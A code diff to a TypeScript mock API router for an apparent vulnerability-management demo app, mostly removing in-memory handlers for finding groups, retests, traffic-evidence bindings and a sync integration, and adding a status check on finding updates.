-      critical: mockFindings.filter((f) => f.severity === "critical").length,
-      high: mockFindings.filter((f) => f.severity === "high").length,
-      medium: mockFindings.filter((f) => f.severity === "medium").length,
-      low: mockFindings.filter((f) => f.severity === "low").length,
-      vulnclasses,
-      tasks,
-    };
-  }
-  if (path === "/exploration/findings/asset-tree") {
-    const list = mockApplyAssetScope(mockFilterFindings(q), null);
-    return { nodes: mockBuildAssetTree(list), finding_total: list.length, truncated: false };
-  }
-  if (path === "/exploration/findings/groups") {
-    const severityOrder = { critical: 4, high: 3, medium: 2, low: 1 } as const;
-    const list = mockApplyAssetScope(mockFilterFindings(q), q.get("asset_scope"));
-
-    const grouped = new Map<string, typeof list>();
-    for (const finding of list) {
-      const key = finding.task_id ?? "__unassigned__";
-      grouped.set(key, [...(grouped.get(key) ?? []), finding]);
-    }
-    const groups = Array.from(grouped, ([key, items]) => {
-      const owner = mockTasks.find((candidate) => candidate.id === key);
-      return {
-        task_id: key === "__unassigned__" ? null : key,
-        task_name: owner?.name ?? "",
-        task_description: owner?.description ?? items[0]?.task_description ?? "",
-        task_status: owner?.status ?? "",
-        count: items.length,
-        critical: items.filter((finding) => finding.severity === "critical").length,
-        high: items.filter((finding) => finding.severity === "high").length,
-        medium: items.filter((finding) => finding.severity === "medium").length,
-        low: items.filter((finding) => finding.severity === "low").length,
-        last_found_at: items.reduce((latest, finding) => (finding.ts > latest ? finding.ts : latest), ""),
-        max_severity: Math.max(...items.map((finding) => severityOrder[finding.severity])),
-      };
-    });
-    groups.sort((left, right) =>
-      q.get("sort") === "severity"
-        ? right.max_severity - left.max_severity || right.last_found_at.localeCompare(left.last_found_at)
-        : right.last_found_at.localeCompare(left.last_found_at),
-    );
-    const rawPage = Number(q.get("page") ?? 1);
-    const rawPageSize = Number(q.get("limit") ?? 10);
-    const page = Number.isFinite(rawPage) && rawPage > 0 ? Math.floor(rawPage) : 1;
-    const pageSize = Number.isFinite(rawPageSize) && rawPageSize > 0 ? Math.min(100, Math.floor(rawPageSize)) : 10;
-    return {
-      items: groups.slice((page - 1) * pageSize, page * pageSize),
-      total: groups.length,
-      finding_total: list.length,
-      page,
-      page_size: pageSize,
-    };
-  }
-  if (path === "/exploration/findings/retests/active" && m === "GET") {
-    return {
-      retests: mockRetests
-        .filter((item) => ["pending", "running"].includes(item.status) && item.conversation_id != null)
-        .map((item) => ({
-          id: item.id,
-          finding_id: D.findings[item.finding_id - 1].id,
-          conversation_id: item.conversation_id,
-          status: item.status,
-        })),
-    };
-  }
-  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "retests") {
-    const finding = mockFindings.find((item) => item.id === seg[2]);
-    if (!finding) throw new Error("漏洞不存在");
-    const findingID = D.findings.findIndex((item) => item.id === finding.id) + 1;
-    if (m === "GET") return { retests: structuredClone(mockRetests.filter((item) => item.finding_id === findingID)) };
-    if (m === "POST") {
-      const existing = mockRetests.find(
-        (item) => item.finding_id === findingID && ["pending", "running"].includes(item.status),
-      );
-      if (existing) return { retest: structuredClone(existing), created: false };
-      const now = new Date().toISOString();
-      const conversationID = mockConversations.reduce((max, item) => Math.max(max, item.id), 0) + 1;
-      mockConversations.unshift({
-        id: conversationID,
-        agent_key: "retester",
-        title: `复测 #${finding.id} · ${finding.name || finding.vulnclass}`,
-        pinned: false,
-        created_at: now,
-        updated_at: now,
-      });
-      const retest: FindingRetest = {
-        id: mockRetests.length + 1,
-        finding_id: findingID,
-        conversation_id: conversationID,
-        status: "running",
-        verdict: "",
-        notes: String(b.notes ?? ""),
-        summary: "",
-        evidence: "",
-        error: "",
-        created_at: now,
-        started_at: now,
-        finished_at: null,
-      };
-      mockRetests.unshift(retest);
-      mockRetestMessages[conversationID] = [
-        {
-          seq: 1,
-          worker: "retester",
-          ts: now,
-          kind: "user",
-          summary: `请复测漏洞 #${finding.id}`,
-          detail: retest.notes,
-        },
-        {
-          seq: 2,
-          worker: "retester",
-          ts: now,
-          kind: "text",
-          summary: "演示复测进行中（未向目标发送请求）",
-          detail: "演示复测进行中（未向目标发送请求）",
-        },
-      ];
-      return { retest: structuredClone(retest), created: true };
-    }
-  }
-  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "deepen" && m === "POST") {
-    const finding = mockFindings.find((candidate) => candidate.id === seg[2]);
-    const description = String(b.description ?? "").trim();
-    if (!description) throw new Error("description is required");
-    if ([...description].length > 4000) throw new Error("description must be at most 4000 characters");
-    if (!finding) throw new Error("finding not found");
-    if (!finding.task_id || !mockTasks.some((candidate) => candidate.id === finding.task_id)) {
-      throw new Error("finding origin task or node is no longer available");
-    }
-    return {
-      task_id: finding.task_id,
-      intent_id: `mock-deepen-${Date.now()}`,
-      state: "open",
-      queued: false,
-    };
-  }
-  // 关联流量证据:列表 / 绑定 / 编辑 / 解绑 / 排序 / 单条报文详情(demo 内存态)。
-  // seg = ["exploration","findings",<id>,"traffic", ...]
-  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "traffic") {
-    const findingID = seg[2];
-    if (!mockFindings.some((item) => item.id === findingID)) throw new Error("漏洞不存在");
-    const bindings = mockTrafficBindings(findingID);
-    const bumpVersion = () => {
-      mockFindingTrafficVersion[findingID] = (mockFindingTrafficVersion[findingID] ?? 1) + 1;
-    };
-
-    // 单条报文详情:GET /traffic/{binding_id}
-    if (seg.length === 5 && seg[4] !== "order" && m === "GET") {
-      const binding = bindings.find((item) => item.id === seg[4]);
-      if (!binding) throw new Error("证据不存在");
-      const body = mockEvidenceBodies[binding.snapshot.source_traffic_id] ?? { req: "", resp: "" };
-      return {
-        binding: structuredClone(binding),
-        request: mockEvidencePreview(body.req),
-        response: mockEvidencePreview(body.resp),
-      };
-    }
-    // 报文正文分页:GET /traffic/{binding_id}/body —— demo 正文不截断,直接返回空续页。
-    if (seg.length === 6 && seg[5] === "body" && m === "GET") {
-      const binding = bindings.find((item) => item.id === seg[4]);
-      if (!binding) throw new Error("证据不存在");
-      const body = mockEvidenceBodies[binding.snapshot.source_traffic_id] ?? { req: "", resp: "" };
-      const side = q.get("side") === "request" ? body.req : body.resp;
-      return mockEvidencePreview(side);
-    }
-    // 绑定流量:POST /traffic
-    if (seg.length === 4 && m === "POST") {
-      const refs = Array.isArray(b.traffic_refs) ? (b.traffic_refs as MockBindingSeed[]) : [];
-      for (const ref of refs) {
-        if (!ref.traffic_id || bindings.some((item) => item.snapshot.source_traffic_id === ref.traffic_id)) continue;
-        bindings.push({
-          id: String(++mockBindingSeq),
-          finding_id: findingID,
-          snapshot_id: `snap-${ref.traffic_id}`,
-          role: ref.role ?? "supporting",
-          note: ref.note ?? "",
-          position: bindings.length,
-          created_at: new Date().toISOString(),
-          snapshot: mockBuildSnapshot(ref.traffic_id),
-        });
-      }
-      bumpVersion();
-      return mockTrafficSummary(findingID);
-    }
-    // 排序:PUT /traffic/order
-    if (seg.length === 5 && seg[4] === "order" && m === "PUT") {
-      const order = Array.isArray(b.binding_ids) ? (b.binding_ids as string[]) : [];
-      bindings.sort((left, right) => order.indexOf(left.id) - order.indexOf(right.id));
-      bumpVersion();
-      return mockTrafficSummary(findingID);
-    }
-    // 编辑说明 / 解绑:PATCH|DELETE /traffic/{binding_id}
-    if (seg.length === 5 && (m === "PATCH" || m === "DELETE")) {
-      const index = bindings.findIndex((item) => item.id === seg[4]);
-      if (index < 0) throw new Error("证据不存在");
-      if (m === "DELETE") {
-        bindings.splice(index, 1);
-      } else {
-        if (typeof b.role === "string") bindings[index].role = b.role as TrafficEvidenceRole;
-        if (typeof b.note === "string") bindings[index].note = b.note;
-      }
-      bumpVersion();
-      return mockTrafficSummary(findingID);
-    }
-    // 列表:GET /traffic
-    return mockTrafficSummary(findingID);
-  }
   // 单条 finding:GET 详情 / PATCH 改状态/严重度/名称/类别(demo 直接改内存对象)。
   if (seg[0] === "exploration" && seg[1] === "findings" && seg.length === 3 && seg[2] !== "stats") {
     const f = mockFindings.find((x) => x.id === seg[2]);
     if (!f) return {};
     if (m === "PATCH") {
-      if (typeof b.status === "string") f.status = b.status as typeof f.status;
+      if (b.status != null) {
+        if (!isWritableFindingStatus(b.status)) throw new Error("bad status");
+        f.status = b.status;
+      }
       if (typeof b.severity === "string") f.severity = b.severity as typeof f.severity;
       if (typeof b.name === "string") f.name = b.name;
       if (typeof b.vulnclass === "string") f.vulnclass = b.vulnclass;
@@ -2094,7 +1345,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return {
       ...f,
       finding_id: f.id,
-      traffic_count: mockTrafficCount(f.id),
       ...(inherited ? { inherited: true, source_task_id: f.task_id } : {}),
     };
   }
@@ -2105,7 +1355,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       ...f,
       report: undefined,
       finding_id: f.id,
-      traffic_count: mockTrafficCount(f.id),
     });
     if (task) {
       const owner = mockTasks.find((item) => item.id === task);
@@ -2117,25 +1366,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           ...(f.task_id !== task ? { inherited: true, source_task_id: f.task_id } : {}),
         }));
     }
-    // 全局:带 page/limit → 分页对象;否则裸数组(dashboard)。
-    if (!q.has("page") && !q.has("limit")) return mockFindings.map(withFid);
-    const sev = { critical: 4, high: 3, medium: 2, low: 1 } as const;
-    const list = mockApplyAssetScope(mockFilterFindings(q), q.get("asset_scope"));
-    list.sort((a, b) =>
-      q.get("sort") === "severity"
-        ? sev[b.severity] - sev[a.severity] || +new Date(b.ts) - +new Date(a.ts)
-        : +new Date(b.ts) - +new Date(a.ts),
-    );
-    const rawPage = Number(q.get("page") ?? 1);
-    const rawPageSize = Number(q.get("limit") ?? 20);
-    const page = Number.isFinite(rawPage) && rawPage > 0 ? Math.floor(rawPage) : 1;
-    const pageSize = Number.isFinite(rawPageSize) && rawPageSize > 0 ? Math.min(200, Math.floor(rawPageSize)) : 20;
-    return {
-      items: list.slice((page - 1) * pageSize, page * pageSize).map(withFid),
-      total: list.length,
-      page,
-      page_size: pageSize,
-    };
+    throw new Error("task is required");
   }
   if (path === "/exploration/intents") {
     if (q.has("page")) {
@@ -2213,11 +1444,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
 
   // ── traffic / audit / settings ──
   if (path === "/audit") return D.audit;
-  if (path === "/traffic" && m === "DELETE") return { deleted: 0 };
-  if (path === "/traffic/hosts" && m === "DELETE") return { deleted: (b.hosts as unknown[])?.length ?? 0 };
-  if (path === "/traffic/hosts") return { hosts: D.trafficHosts };
-  if (path === "/traffic") return D.traffic;
-  if (path === "/traffic/exchange") return D.trafficDetail;
   if (path === "/settings" && m === "GET") return D.settings;
   if (path === "/settings" && m === "PUT") return { ...D.settings, ...b };
   if (path === "/settings/web-search/test") return { ok: true, count: 5, backend: D.settings.web_search_backend };
@@ -2288,16 +1514,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   // ── conversations ──
   if (path === "/conversations" && m === "GET") {
     sortMockConversations();
-    return {
-      conversations: structuredClone(
-        mockConversations.map((conversation) => ({
-          ...conversation,
-          running: mockRetests.some(
-            (item) => item.conversation_id === conversation.id && ["pending", "running"].includes(item.status),
-          ),
-        })),
-      ),
-    };
+    return { conversations: structuredClone(mockConversations) };
   }
   if (path === "/conversations" && m === "POST") {
     const now = new Date().toISOString();
@@ -2328,10 +1545,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "conversations" && seg.length === 2 && m === "DELETE") {
     const id = Number(seg[1]);
-    stopMockRetest(id);
     const index = mockConversations.findIndex((item) => item.id === id);
     if (index >= 0) mockConversations.splice(index, 1);
-    for (const retest of mockRetests) if (retest.conversation_id === id) retest.conversation_id = null;
     return { deleted: id };
   }
   if (path === "/conversations/delete/batch" && m === "POST") {
@@ -2342,27 +1557,21 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       const index = mockConversations.findIndex((item) => item.id === id);
       if (index < 0) return { id, ok: false, error: "conversation not found" };
       mockConversations.splice(index, 1);
-      stopMockRetest(id);
-      for (const retest of mockRetests) if (retest.conversation_id === id) retest.conversation_id = null;
       return { id, ok: true };
     });
     return { items };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && seg.length === 3 && m === "GET") {
-    const items = mockRetestMessages[Number(seg[1])] ?? D.conversationMessages[Number(seg[1])] ?? [];
-    const running = mockRetests.some(
-      (item) => item.conversation_id === Number(seg[1]) && ["pending", "running"].includes(item.status),
-    );
-    return { items, cursor: items.length ? items[items.length - 1].seq : 0, running };
+    const items = D.conversationMessages[Number(seg[1])] ?? [];
+    return { items, cursor: items.length ? items[items.length - 1].seq : 0, running: false };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && seg.length === 4) {
-    const msgs = mockRetestMessages[Number(seg[1])] ?? D.conversationMessages[Number(seg[1])] ?? [];
+    const msgs = D.conversationMessages[Number(seg[1])] ?? [];
     const a = msgs.find((x) => x.seq === Number(seg[3]));
     return { detail: a?.detail ?? a?.summary ?? "" };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && m === "POST") return { status: "ok" };
   if (seg[0] === "conversations" && seg[2] === "stop") {
-    stopMockRetest(Number(seg[1]));
     return { status: "stopped" };
   }
 
@@ -2377,13 +1586,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "mcp" && seg[2] === "tools") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
   if (seg[0] === "mcp" && seg[2] === "refresh") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
   if (seg[0] === "mcp" && seg.length === 2 && m === "DELETE") return { deleted: Number(seg[1]) };
-
-  // ── scopesentry（demo：未配置）──
-  if (path === "/sync/scopesentry/status")
-    return { exists: false, configured: false, enabled: false, reachable: false, tools: [] };
-  if (path === "/sync/scopesentry/projects") return { projects: [], tag: {} };
-  if (path === "/sync/scopesentry/tasks") return { tasks: [] };
-  if (path === "/sync/scopesentry/sync") return { synced: {}, companies: null, warnings: null, errors: null };
 
   // ── skills ──
   if (path === "/skills" && m === "GET") return { skills: D.skills };
